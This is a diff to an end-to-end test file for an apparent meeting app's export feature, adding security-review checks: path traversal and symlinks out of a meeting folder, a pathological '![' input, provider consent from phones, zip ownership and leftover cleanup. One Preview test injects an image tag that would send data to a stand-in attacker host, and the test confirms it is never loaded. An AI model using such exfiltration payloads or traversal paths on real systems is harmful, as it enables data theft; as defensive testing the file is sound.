@@ -20,6 +20,16 @@
 //   mid-way: nothing half-written left, nor the work it made. Not enough room: said, nothing made.
 //   Another at once: refused. A folder's: named by the folder, renamed with every meeting in it. For
 //   a phone: made into the cache and taken from there. zip64 (zipout.js with ZIP64): read back whole.
+//   What it may read and say (the security review's): only a meeting's own pictures and videos (one
+//   meeting.json or videos.json names outside its folder, or a link out, stays out); a combined summary
+//   only when it's of exactly these meetings and up to date (one you changed of other meetings, or
+//   one there's no model to write again: each one's summary instead, said); a document of "![" lines
+//   doesn't hold the server; PDFs stored; the room counted from the pictures inside the documents and
+//   on the disk smaller copies are made on; a new export after Cancel waits until it has unwound;
+//   from a phone, each AI provider what's written first goes to is asked about (an export, and a
+//   folder's combined summary), and the zip is that phone's alone; a renamed folder keeps its
+//   combined summary. A second Bridge AI: what an export left behind is gone as it opens, and a
+//   finished one's zip is gone after the time it's kept (BRIDGE_TEST_EXPORT_KEEP_MS).
 //   The app (Chromium and WebKit, light and dark, computer and phone): the bar's Export…, Move to a
 //   folder and the series' folder offered; the dialog (zip by default for several, Word, each part
 //   with its size, the total changing as they're ticked, Preview of the combined summary, the Smart
@@ -31,10 +41,12 @@
 import fs from 'node:fs'
 import path from 'node:path'
 import crypto from 'node:crypto'
+import zlib from 'node:zlib'
 import { execFileSync } from 'node:child_process'
 import JSZip from 'jszip'
-import { startKit, startRelay, startModel, checks, until, sleep, browser, page, shot, phoneFaults, phoneNotes, phoneSaw, browserNotice, noServiceWorker, TEST, ROOT } from '../lib/harness.mjs'
+import { startKit, startRelay, startModel, startLocalModel, checks, until, sleep, browser, page, shot, phoneFaults, phoneNotes, phoneSaw, browserNotice, noServiceWorker, TEST, ROOT } from '../lib/harness.mjs'
 import { chartPng } from '../lib/wordfile.mjs'
+import { linkAs } from '../lib/linkclient.mjs'
 import { problems as wordProblems } from '../lib/docxcheck.mjs'
 
 const { ok, done } = checks('meetings-export-zip')
@@ -62,6 +74,13 @@ async function methods(file) {
   const z = await openZip(file)
   try { return Object.fromEntries([...z.entries.values()].map((e) => [e.name, e.method])) } finally { await z.close() }
 }
+// A PNG of noise, stored (not packed): about w × h × 3 bytes, as a big photo of the screen is.
+const chunk = (type, data) => { const td = Buffer.concat([Buffer.from(type, 'latin1'), data]); const b = Buffer.alloc(8 + td.length); b.writeUInt32BE(data.length, 0); td.copy(b, 4); b.writeUInt32BE(zlib.crc32(td) >>> 0, 4 + td.length); return b }
+const noisePng = (w, h) => {
+  const ihdr = Buffer.alloc(13); ihdr.writeUInt32BE(w, 0); ihdr.writeUInt32BE(h, 4); ihdr[8] = 8; ihdr[9] = 2
+  const raw = crypto.randomBytes((w * 3 + 1) * h); for (let y = 0; y < h; y++) raw[y * (w * 3 + 1)] = 0
+  return Buffer.concat([Buffer.from([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a]), chunk('IHDR', ihdr), chunk('IDAT', zlib.deflateSync(raw, { level: 0 })), chunk('IEND', Buffer.alloc(0))])
+}
 const docxText = async (buf) => ((await (await JSZip.loadAsync(buf)).file('word/document.xml')?.async('string')) || '').replace(/<w:tab\/>/g, ' ').replace(/<\/w:p>/g, '\n').replace(/<[^>]+>/g, '')
 
 const relay = await startRelay('meetings-export-zip')
@@ -75,8 +94,9 @@ try {
       fs.writeFileSync(path.join(data, 'relay.json'), JSON.stringify(relay.relayFile))
       fs.writeFileSync(path.join(bin, 'encoder'), `#!/bin/sh\nexec "${process.execPath}" "${path.join(TEST, 'stand-ins', 'video-encoder.cjs')}" "$@"\n`, { mode: 0o755 })
       fs.writeFileSync(path.join(bin, 'disk-free'), String(100e9))
+      fs.writeFileSync(path.join(bin, 'work-free'), String(100e9))
       fs.writeFileSync(path.join(bin, 'encoder.json'), JSON.stringify({ mode: 'ok', seconds: 600, bytes: 3e6, steps: 2, stepMs: 100 }))
-      return { BRIDGE_FFMPEG: path.join(bin, 'encoder'), BRIDGE_AVCONVERT: 'none', BRIDGE_AFCONVERT: 'none', BRIDGE_TEST_ENCODER: path.join(bin, 'encoder.json'), BRIDGE_TEST_ENCODER_LOG: path.join(bin, 'encoder.log'), BRIDGE_TEST_DISK_FREE: path.join(bin, 'disk-free'), BRIDGE_TEST_SHRINK_MS: '20000', BRIDGE_TEST_EXPORT_MS: '250', BRIDGE_COMPUTER_NAME: 'Studio' }
+      return { BRIDGE_FFMPEG: path.join(bin, 'encoder'), BRIDGE_AVCONVERT: 'none', BRIDGE_AFCONVERT: 'none', BRIDGE_TEST_ENCODER: path.join(bin, 'encoder.json'), BRIDGE_TEST_ENCODER_LOG: path.join(bin, 'encoder.log'), BRIDGE_TEST_DISK_FREE: path.join(bin, 'disk-free'), BRIDGE_TEST_EXPORT_WORK_FREE: path.join(bin, 'work-free'), BRIDGE_TEST_SHRINK_MS: '20000', BRIDGE_TEST_EXPORT_MS: '250', BRIDGE_COMPUTER_NAME: 'Studio' }
     },
   })
   const api = kit.api
@@ -224,6 +244,8 @@ try {
       if (jp?.state === 'done') {
         const z = await unzip(path.join(notes, jp.name))
         ok(Object.keys(z).length === 6 && Object.entries(z).every(([n, x]) => n.endsWith('.pdf') && x.data.subarray(0, 5).toString('latin1') === '%PDF-') && !Object.keys(z).some((n) => /video|Screenshots/.test(n)), 'PDF, the videos and pictures left out: the documents only, each a PDF', Object.keys(z))
+        const meth = await methods(path.join(notes, jp.name))
+        ok(Object.values(meth).length === 6 && Object.values(meth).every((x) => x === 0), 'the PDFs stored as they are (their pages are packed already), not packed again', meth)
         fs.rmSync(path.join(notes, jp.name))
       } else ok(false, 'PDF made', jp)
     })
@@ -283,8 +305,16 @@ try {
       ok(busy?.status === 409 && /Another export is being made/.test(busy.message), 'another at once: refused, saying why', busy?.message)
       const c = await api(`/meetings/export/${j0.id}/cancel`, {})
       ok(c.state === 'cancelled', 'Cancel: stopped at once', c)
+      // (It tidies away what it wrote, a pause long here: BRIDGE_TEST_EXPORT_MS.) One asked for
+      // meanwhile waits for that, so the two never write beside each other.
+      const soon = await err('/meetings/export', { ids: [W3.id], parts: { combined: false, videos: false } })
+      ok(soon?.status === 409 && soon.j?.code === 'busy' && soon.j?.unwinding === true && /still being tidied away/.test(soon.message), 'another right after Cancel: held until the first has unwound, saying so', soon && { status: soon.status, j: soon.j })
       const clean = await until(() => !leftovers().length && !zipsIn().length, 8000, 100)
       ok(!!clean, 'and nothing half-written is left: no zip, no part of one, nothing in the cache', { left: leftovers(), zips: zipsIn() })
+      const after = await until(() => job({ ids: [W3.id], parts: { combined: false, videos: false } }).catch(() => null), 8000, 100)
+      const a2 = after && await ended(after.id)
+      ok(a2?.state === 'done', 'and once it has, the next one starts', a2)
+      if (a2?.name) fs.rmSync(path.join(notes, a2.name), { force: true })
     })
     await part('room', async () => {
       fs.writeFileSync(path.join(kit.bin, 'disk-free'), String(1.05e9))
@@ -293,6 +323,119 @@ try {
       const j = await ended((await job({ ids: [W1.id, W2.id] })).id)
       ok(j?.state === 'failed' && /^There isn't room on this computer's disk for the zip: it needs about .+, with 1 GB kept free for recordings, and .+ is free\. Free some space, or leave the videos out\.$/.test(j.error) && !zipsIn().length && !leftovers().length, 'not enough room: said, and nothing made', j?.error)
       fs.writeFileSync(path.join(kit.bin, 'disk-free'), String(100e9))
+      // The documents as big as what's in them: a transcript holding six big pictures of the screen
+      // is as big as they are, not the 2 MB a meeting it was taken to be.
+      const G = await made('Big pictures', 1, { said: [['you', 1, 'Six slides.']], summary: '## Summary\n- Six slides.\n' })
+      for (let i = 0; i < 6; i++) await fetch(`${kit.url}/api/meetings/${G.id}/captures?kind=screen&t=${2 + i}`, { method: 'POST', headers: { 'content-type': 'image/png' }, body: noisePng(620, 560) })
+      const gp = (await api('/meetings/export/plan', { ids: [G.id] })).meetings[0]
+      const pics = gp.screenshots.bytes + gp.pictures.bytes
+      const docs = gp.summary.docx + gp.transcript.docx + (gp.notes?.docx || 0)
+      ok(pics > 5e6 && docs > pics / 2, 'setup: six big pictures, the transcript holding them', { pics, docs })
+      fs.writeFileSync(path.join(kit.bin, 'disk-free'), String(1024 ** 3 + pics + 2e6 + (docs - 2e6) / 2))
+      const gj = await ended((await job({ ids: [G.id], parts: { videos: false } })).id)
+      ok(gj?.state === 'failed' && /^There isn't room on this computer's disk for the zip/.test(gj.error || '') && !zipsIn().length, "the room asked for counts the pictures in the documents (not 2 MB a meeting): refused when they don't fit", gj && { state: gj.state, error: gj.error })
+      for (const z of zipsIn()) fs.rmSync(path.join(notes, z), { force: true })
+      fs.writeFileSync(path.join(kit.bin, 'disk-free'), String(100e9))
+      await api('/meetings/bulk', { ids: [G.id], action: 'archive' })
+      // Smaller copies are made where Bridge AI keeps its work (another disk, here): its room too.
+      fs.writeFileSync(path.join(kit.bin, 'work-free'), String(1024 ** 3 + 10e6))
+      const wj = await ended((await job({ ids: [W1.id], parts: { combined: false }, smaller: true })).id)
+      ok(wj?.state === 'failed' && /^There isn't room on the disk Bridge AI makes smaller videos on: one needs about .+, with 1 GB kept free, and .+ is free\. Leave Smaller videos out, or free some space\.$/.test(wj.error || '') && !zipsIn().length && !leftovers().length, "Smaller videos: the disk they're made on is asked too, and too full is said, nothing made", wj && { state: wj.state, error: wj.error })
+      for (const z of zipsIn()) fs.rmSync(path.join(notes, z), { force: true })
+      fs.writeFileSync(path.join(kit.bin, 'work-free'), String(100e9))
+    })
+
+    // ---------- What's read into it, and what it says (the security review's) ----------
+    await part('only its own files', async () => {
+      // meeting.json and videos.json are files like any other: one naming a file outside the
+      // meeting's folder, or its own name but a link out, isn't read into the zip.
+      const E = await made('Crafted files', 1, { said: [['you', 1, 'Hello.']] })
+      const dir = dirOf(E.id)
+      const secret = path.join(kit.data, 'outside-secret.png')
+      const secretV = path.join(kit.data, 'outside-video.mp4')
+      fs.writeFileSync(secret, Buffer.concat([chartPng(200, 100), Buffer.from('OUTSIDE-THE-MEETING-SECRET')]))
+      fs.writeFileSync(secretV, Buffer.concat([clip, Buffer.from('OUTSIDE-THE-MEETING-SECRET')]))
+      fs.mkdirSync(path.join(dir, 'captures'), { recursive: true })
+      let linked = true
+      try { fs.symlinkSync(secret, path.join(dir, 'captures', 'linked.png')); fs.symlinkSync(secretV, path.join(dir, 'video-2.mp4')) } catch { linked = false }
+      const at = new Date(Date.now() - 3600e3).toISOString()
+      const mf = path.join(dir, 'meeting.json')
+      const m = JSON.parse(fs.readFileSync(mf, 'utf8'))
+      const pic = (id, file) => ({ id, file, t: 1, at, kind: 'screen', note: id, read: 'no' })
+      m.captures = [pic('up', '../../outside-secret.png'), pic('abs', secret), ...(linked ? [pic('link', 'captures/linked.png')] : [])]
+      fs.writeFileSync(mf, JSON.stringify(m))
+      const vid = (id, file) => ({ id, file, type: 'video/mp4', t: 0, at, lastAt: at, endedAt: at, bytes: clip.length + 26, seconds: 60, seq: 9, state: 'done', why: null, label: 'Slides', sound: 'mic', size: null })
+      fs.writeFileSync(path.join(dir, 'videos.json'), JSON.stringify([vid('1', '../../outside-video.mp4'), ...(linked ? [vid('2', 'video-2.mp4')] : [])]))
+      const j = await ended((await job({ ids: [E.id], format: 'md', parts: { pictures: true, videos: true } })).id)
+      let leaked = []
+      if (j?.state === 'done') {
+        const z = await unzip(path.join(notes, j.name))
+        leaked = Object.entries(z).filter(([, x]) => x.data.includes('OUTSIDE-THE-MEETING-SECRET')).map(([n]) => n)
+        fs.rmSync(path.join(notes, j.name))
+      }
+      ok(j?.state === 'done' && !leaked.length, "a picture or video its meeting.json or videos.json names outside the meeting's folder (../, a path elsewhere, a link out) isn't in the zip", { state: j?.state, error: j?.error, leaked })
+      ok(/Crafted files: a video of it isn't where Bridge AI keeps it, so it isn't in the zip\./.test((j?.notes || []).join(' ')), 'and a video left out is said', j?.notes)
+      await api('/meetings/bulk', { ids: [E.id], action: 'archive' })
+    })
+    await part('a document of "![" lines', async () => {
+      // Its pictures are looked for in a time its length takes, not its length squared: the server
+      // goes on answering while it's written.
+      const R = await made('Long notes', 1, { said: [['you', 1, 'Notes follow.']], mine: '![\n'.repeat(60000) })
+      const j0 = await job({ ids: [R.id], format: 'md', parts: { summary: false, transcript: false, pictures: false, videos: false } })
+      let most = 0
+      for (let s = 0; s < 400; s++) {
+        const t = Date.now()
+        const x = await api(`/meetings/export/${j0.id}`)
+        most = Math.max(most, Date.now() - t)
+        if (x.state !== 'running') break
+        await sleep(50)
+      }
+      const j = await ended(j0.id)
+      ok(j?.state === 'done' && most < 1000, `the server goes on answering while it's written (the longest wait ${most} ms)`, { most, state: j?.state })
+      if (j?.name) fs.rmSync(path.join(notes, j.name), { force: true })
+      await api('/meetings/bulk', { ids: [R.id], action: 'archive' })
+    })
+    await part('a combined summary of other meetings', async () => {
+      const many = (q) => api(`/meetings/many/smart?${new URLSearchParams(q)}`)
+      const written = (q) => until(async () => { const v = await many(q); return v.markdown && !v.working ? v : null }, 60000, 200)
+      const combinedText = async (j) => { const z = await unzip(path.join(notes, j.name)); const n = Object.keys(z).find((x) => /^00 Combined summary/.test(x)); return n ? (n.endsWith('.docx') ? await docxText(z[n].data) : z[n].data.toString('utf8')) : '' }
+      // One you changed, then a meeting moved out of the folder: it's of other meetings now.
+      const C1 = await made('Client sync', 4, { said: [['you', 1, 'Client sync on the launch plan.']], summary: '## Summary\n- The launch plan.\n' })
+      const C2 = await made('Client demo', 3, { said: [['you', 1, 'Client demo of the beta.']], summary: '## Summary\n- The beta demo.\n' })
+      const Q = await made('Internal margin floor', 2, { said: [['you', 1, 'Our floor is INTERNAL-MARGIN-FLOOR percent.']], summary: '## Summary\n- INTERNAL-MARGIN-FLOOR.\n' })
+      await api('/meetings/bulk', { ids: [C1.id, C2.id, Q.id], action: 'folder', folder: 'Client' })
+      await api('/meetings/many/smart', { folder: 'Client' })
+      const v = await written({ folder: 'Client' })
+      ok(/Internal margin floor/.test(v?.markdown || ''), 'setup: the folder\'s combined summary names all three', (v?.markdown || '').slice(0, 300))
+      await api('/meetings/many/smart', { folder: 'Client', markdown: `${v.markdown}\n\nA line of my own.\n` }, 'PUT')
+      await api(`/meetings/${Q.id}`, { folder: 'Internal' }, 'PATCH')
+      const pl = await api('/meetings/export/plan', { folder: 'Client' })
+      ok(pl.combined?.smart === false && pl.combined?.edited === true && pl.combined?.write === false, 'the plan: the combined summary you changed is of other meetings now, so not used, and not written over', pl.combined)
+      const pv = await api('/meetings/export/combined?folder=Client')
+      ok(!/Internal margin floor|A line of my own/.test(pv.markdown) && pv.smart === false && pv.edited === true, 'its Preview: each meeting\'s summary, not the one of other meetings', { smart: pv.smart, edited: pv.edited, md: pv.markdown.slice(0, 300) })
+      const j = await ended((await job({ folder: 'Client', format: 'docx', parts: { videos: false } })).id)
+      const t = j?.state === 'done' ? await combinedText(j) : ''
+      ok(j?.state === 'done' && /Client sync/.test(t) && !/Internal margin floor|INTERNAL-MARGIN-FLOOR|A line of my own/.test(t), "the zip's combined summary is of the meetings in it: none that has left the folder", { state: j?.state, text: t.slice(0, 500) })
+      ok(/The combined summary you changed is of other meetings, or they've changed since, so each meeting's summary is in it instead\./.test((j?.notes || []).join(' ')), 'and that is said', j?.notes)
+      if (j?.name) fs.rmSync(path.join(notes, j.name), { force: true })
+      // Not changed by you, and the model can't be reached to write it again: each one's summary,
+      // as said (not the one of other meetings).
+      const P1 = await made('Partner call', 4, { said: [['you', 1, 'Partner call about pricing.']], summary: '## Summary\n- Pricing.\n' })
+      const P2 = await made('Partner follow-up', 3, { said: [['you', 1, 'Partner follow-up.']], summary: '## Summary\n- Follow-up.\n' })
+      const P3 = await made('Partner internal', 2, { said: [['you', 1, 'PARTNER-INTERNAL-ONLY numbers.']], summary: '## Summary\n- PARTNER-INTERNAL-ONLY.\n' })
+      await api('/meetings/bulk', { ids: [P1.id, P2.id, P3.id], action: 'folder', folder: 'Partner' })
+      await api('/meetings/many/smart', { folder: 'Partner' })
+      ok(/Partner internal/.test((await written({ folder: 'Partner' }))?.markdown || ''), 'setup: the Partner folder\'s combined summary names all three')
+      await api(`/meetings/${P3.id}`, { folder: 'Internal' }, 'PATCH')
+      ok((await many({ folder: 'Partner' })).stale === true, 'a meeting moved out: the folder\'s combined summary is out of date')
+      await api('/providers/openai', { values: { OPENAI_API_KEY: 'sk-test', OPENAI_BASE_URL: 'http://127.0.0.1:9/v1' } }, 'PUT')
+      const k = await ended((await job({ folder: 'Partner', format: 'md', parts: { videos: false } })).id)
+      await api('/providers/openai', { values: { OPENAI_API_KEY: 'sk-test', OPENAI_BASE_URL: `${model.url}/v1` } }, 'PUT')
+      const u = k?.state === 'done' ? await combinedText(k) : ''
+      ok(k?.state === 'done' && /Partner call/.test(u) && !/Partner internal|PARTNER-INTERNAL-ONLY/.test(u), 'no model to write it again: the combined summary in the zip is each one\'s, of the meetings in it', { state: k?.state, text: u.slice(0, 500) })
+      ok(/The combined summary couldn't be written by AI \(.+\), so each meeting's summary is in it instead\./.test((k?.notes || []).join(' ')), 'as its note says', k?.notes)
+      if (k?.name) fs.rmSync(path.join(notes, k.name), { force: true })
+      await api('/meetings/bulk', { ids: [C1.id, C2.id, Q.id, P1.id, P2.id, P3.id], action: 'archive' })
     })
 
     // ---------- A folder ----------
@@ -300,9 +443,14 @@ try {
       await api('/meetings/bulk', { ids: WS.map((w) => w.id), action: 'folder', folder: 'Workshop' })
       const pl = await api('/meetings/export/plan', { folder: 'Workshop' })
       ok(pl.name === `Workshop (${dates}).zip` && pl.meetings.length === 3, 'a folder\'s: its meetings, named by the folder', pl.name)
+      await api('/meetings/many/smart', { folder: 'Workshop' })
+      const before = await until(async () => { const v = await api('/meetings/many/smart?folder=Workshop').catch(() => ({})); return v.markdown && !v.working ? v : null }, 60000, 200)
       const r = await api('/meetings/folders/rename', { from: 'Workshop', to: 'Design workshop' })
       const list = (await api('/meetings')).meetings
       ok(r.n === 3 && WS.every((w) => list.find((m) => m.id === w.id)?.folder === 'Design workshop'), 'renamed: every meeting in it moves with it', r)
+      const after = await api(`/meetings/many/smart?${new URLSearchParams({ folder: 'Design workshop' })}`).catch(() => ({}))
+      const ep = await api('/meetings/export/plan', { folder: 'Design workshop' })
+      ok(!!before?.markdown && after.markdown && !after.stale && ep.combined?.smart === true && !(await api('/meetings/many/smart?folder=Workshop').catch(() => ({}))).markdown, 'and its combined summary goes with it: kept by the new name, up to date, in its export', { before: !!before?.markdown, after: { has: !!after.markdown, stale: after.stale }, plan: ep.combined })
       const none = await err('/meetings/export/plan', { folder: 'Nothing here' })
       ok(none?.status === 404 && /No meetings are in "Nothing here"/.test(none.message), 'a folder with nothing in it: said', none?.message)
     })
@@ -315,6 +463,60 @@ try {
       const buf = Buffer.from(await r.arrayBuffer())
       ok(r.ok && r.headers.get('content-type') === 'application/zip' && buf.subarray(0, 4).toString('latin1') === 'PK\x03\x04' && buf.length === j.bytes, 'and taken from there whole', { status: r.status, size: buf.length })
       fs.rmSync(path.join(cache, j.id), { recursive: true, force: true }) // (kept a day for the phone, else)
+    })
+    // From a phone (a Node phone through the relay, as the phone page asks): what's written first by
+    // AI goes only to providers that phone allowed, each meeting's own (not the first one's alone);
+    // and a zip made for one phone is that phone's.
+    await part('from a phone: each provider asked, the zip its own', async () => {
+      ok(!!(await until(async () => (await api('/relay')).online, 20000)), 'setup: Studio is connected to its relay')
+      const ollama = await startLocalModel('meetings-export-zip', 'ollama', [{ name: 'llama3.2:3b', context: 131072, loaded: 8192, params: '3.2B' }])
+      const pair = async (name) => {
+        const ph = await linkAs(relay.url, { code: (await api('/relay/pair', {})).pairing.code, name, about: { name } })
+        const d = await until(async () => (await api('/relay')).devices.find((x) => x.name === name && x.kind !== 'computer'), 10000, 200)
+        if (d) await api(`/relay/devices/${d.id}/keep`, {})
+        return ph
+      }
+      let one = null
+      let two = null
+      try {
+        await api('/providers/ollama', { values: { OLLAMA_HOST: ollama.url } }, 'PUT')
+        await api('/settings', { jobModels: { notes: ['ollama:llama3.2:3b'] } }, 'PATCH')
+        // A's notes on this computer (Ollama); B's once picked to be OpenAI's: written there from now on.
+        const A = await made('Phone standup', 2, { said: [['you', 1, 'Standup line.']] })
+        const B = await made('Board prep', 1, { said: [['you', 1, 'CONFIDENTIAL-BOARD-NUMBERS for the board.']] })
+        await api(`/meetings/${B.id}/summary`, { model: 'openai:gpt-5' })
+        await until(async () => !(await api(`/meetings/${B.id}`)).summarizing, 30000, 200)
+        await api('/meetings/bulk', { ids: [A.id, B.id], action: 'folder', folder: 'Team' })
+        for (const id of [A.id, B.id]) fs.rmSync(path.join(dirOf(id), 'smart.json'), { force: true })
+        one = await pair('Pocket one')
+        const ask = (m, u, body, o) => one.request(m, u, body, o)
+        const sent = () => model.asked(/CONFIDENTIAL-BOARD-NUMBERS/).length
+        const s0 = sent()
+        const ex = await ask('POST', '/api/meetings/export', { ids: [A.id, B.id], format: 'md', to: 'phone', parts: { combined: false, videos: false, sound: false } })
+        if (ex.status === 200 && ex.json?.id) await ended(ex.json.id)
+        ok(ex.status === 409 && sent() === s0, "an export from a phone of A (on this computer) then B (OpenAI): held for OpenAI's OK before anything is written, B's words not sent", { status: ex.status, json: ex.json, sentToOpenAI: sent() - s0 })
+        const mm = await ask('POST', '/api/meetings/many/smart', { folder: 'Team' })
+        await until(async () => !(await api('/meetings/many/smart?folder=Team')).working, 30000, 200)
+        ok(mm.status === 409 && sent() === s0, "a folder's combined summary from a phone: held the same way", { status: mm.status, json: mm.json, sentToOpenAI: sent() - s0 })
+        // Nothing to write (no summaries in it): made, and only for the phone that asked.
+        const mine = await ask('POST', '/api/meetings/export', { ids: [A.id], format: 'md', to: 'phone', parts: { summary: false, combined: false, videos: false, sound: false } })
+        const mj = mine.status === 200 && await ended(mine.json.id)
+        ok(mj?.state === 'done', 'setup: a zip made for Pocket one', { status: mine.status, json: mine.json, mj })
+        if (mj?.state === 'done') {
+          two = await pair('Pocket two')
+          const theirs = await two.request('GET', `/api/meetings/export/${mj.id}/file`, null, { bytes: true })
+          const own = await ask('GET', `/api/meetings/export/${mj.id}/file`, null, { bytes: true })
+          const head = own.bytes ? Buffer.from(own.bytes).subarray(0, 4).toString('latin1') : ''
+          ok(theirs.status === 403 && theirs.json?.code === 'notYours' && own.status === 200 && head === 'PK\u0003\u0004', 'the zip goes only to the phone that asked: another of your phones is refused', { theirs: { status: theirs.status, json: theirs.json }, own: { status: own.status, head } })
+          fs.rmSync(path.join(cache, mj.id), { recursive: true, force: true })
+        }
+        await api('/meetings/bulk', { ids: [A.id, B.id], action: 'archive' })
+      } finally {
+        one?.close?.()
+        two?.close?.()
+        await api('/settings', { jobModels: { notes: ['openai:gpt-5'] } }, 'PATCH')
+        await ollama.stop()
+      }
     })
 
     // ---------- zip64 ----------
@@ -335,6 +537,45 @@ try {
       try { unzipOk = /No errors detected/.test(execFileSync('unzip', ['-t', f], { encoding: 'utf8' })) } catch (e) { unzipOk = e.code === 'ENOENT' ? 'no unzip' : false }
       ok(sha(back['2026-12-08 Design workshop – day 1/Screen video.mp4'].data) === sha(fs.readFileSync(big)) && m['00 Combined summary.md'] === 8 && m['2026-12-08 Design workshop – day 1/Screen video.mp4'] === 0 && unzipOk !== false && fs.readFileSync(f).includes(Buffer.from([0x50, 0x4b, 0x06, 0x06])),
         'zip64, as a zip past 4 GB is written: read back whole by JSZip, zip.js and unzip', { methods: m, unzipOk })
+    })
+
+    // ---------- Another Bridge AI: what's left behind, and a day's keeping ----------
+    await part('left behind, kept a while', async () => {
+      let k2 = null
+      try {
+        k2 = await startKit('meetings-export-zip-2', {
+          env: ({ data }) => {
+            const home = path.join(path.dirname(data), 'home')
+            const n2 = path.join(home, 'Meeting notes')
+            const c = JSON.parse(fs.readFileSync(path.join(data, 'config.json'), 'utf8'))
+            fs.writeFileSync(path.join(data, 'config.json'), JSON.stringify({ ...c, meetings: { autoSummary: false, cleanup: false, nameSpeakers: false, folder: n2 } }))
+            // Bridge AI closed in the middle of two: a zip half-written beside where it went, and a
+            // job's work in the cache. Both new (a minute old).
+            fs.mkdirSync(n2, { recursive: true })
+            fs.writeFileSync(path.join(n2, '.bridge-export-abc123.zip.part'), 'half')
+            fs.mkdirSync(path.join(data, 'cache', 'meetexport', 'abc123'), { recursive: true })
+            fs.writeFileSync(path.join(data, 'cache', 'meetexport', 'abc123', 'Design workshop.zip'), 'half')
+            return { BRIDGE_TEST_EXPORT_KEEP_MS: '3000' }
+          },
+        })
+        const n2 = path.join(k2.home, 'Meeting notes')
+        const left2 = () => [...fs.readdirSync(n2).filter((f) => f.startsWith('.bridge-export')), ...(fs.existsSync(path.join(k2.data, 'cache', 'meetexport')) ? fs.readdirSync(path.join(k2.data, 'cache', 'meetexport')) : [])]
+        const gone = await until(() => !left2().length, 10000, 200)
+        ok(!!gone, 'what an export left when Bridge AI closed is gone as it opens again', left2())
+        await k2.api('/setup', { name: 'Sam Tester' })
+        const M = await k2.api('/meetings', { title: 'Kept a while', call: false })
+        await k2.api(`/meetings/${M.id}/stop`, {})
+        fs.appendFileSync(path.join(k2.data, 'meetings', M.id, 'transcript.jsonl'), `${JSON.stringify({ src: 'you', t0: 1, t1: 3, text: 'Hello.', engine: 'test' })}\n`)
+        const j0 = await k2.api('/meetings/export', { ids: [M.id], format: 'md', to: 'phone', parts: { summary: false } })
+        const j = await until(async () => { const x = await k2.api(`/meetings/export/${j0.id}`); return x.state !== 'running' && x }, 30000, 100)
+        const first = await fetch(`${k2.url}/api/meetings/export/${j0.id}/file`)
+        await first.arrayBuffer()
+        await sleep(3500)
+        const later = await fetch(`${k2.url}/api/meetings/export/${j0.id}/file`)
+        ok(j?.state === 'done' && first.status === 200 && later.status === 404 && /isn't there any more/.test((await later.json().catch(() => ({}))).error || ''), "a finished export's zip is taken only while it's kept, then it isn't there any more", { state: j?.state, first: first.status, later: later.status })
+      } finally {
+        await k2?.stop()
+      }
     })
   }
 
@@ -411,9 +652,22 @@ try {
     ok(!!t1 && !!t2 && /^About /.test(t0) && !(await dlg.locator('.mt-x-row[data-part="smaller"]').count()), 'the total as the ticks change: less without the videos (and no Smaller videos then), more with the sound', { t0, t1, t2 })
     await dlg.locator('.mt-x-row[data-part="videos"] input').check()
     await dlg.locator('.mt-x-row[data-part="sound"] input').uncheck()
+    // (Its Markdown with a picture from elsewhere in it, as an edit or a model's answer could hold:
+    // shown as the Smart Summary's own view shows one, never loaded.)
+    const away = []
+    await p.route('https://attacker.example/**', (r) => { away.push(r.request().url()); return r.fulfill({ status: 200, contentType: 'image/png', body: chartPng(10, 10) }) })
+    await p.route('**/api/meetings/export/combined**', async (r) => {
+      const res = await r.fetch()
+      const j = await res.json()
+      await r.fulfill({ response: res, json: { ...j, markdown: `${j.markdown}\n\n<img src="https://attacker.example/a.png?d=leak">\n\n![chart](https://attacker.example/b.png?d=leak)\n` } })
+    })
     await dlg.locator('.mt-x-preview-btn').click()
     const pv = await settle(async () => { const x = await dlg.locator('.mt-x-preview').innerText().catch(() => ''); return /Contents/.test(x) && WS.every((w) => x.includes(w.title)) && x })
     ok(!!pv, 'Preview: the combined summary, as it would go in', pv || await dlg.locator('.mt-x-preview').innerText().catch(() => ''))
+    await sleep(800)
+    ok(!away.length && !(await dlg.locator('.mt-x-preview img[src*="attacker"]').count()), 'Preview: a picture from elsewhere in it is never loaded', away)
+    await p.unroute('**/api/meetings/export/combined**')
+    await p.unroute('https://attacker.example/**')
     await shot(p, `${tag}export-dialog`)
     await dlg.locator('.mt-x-preview-btn').click()
     // Cancel while it's made: nothing left.
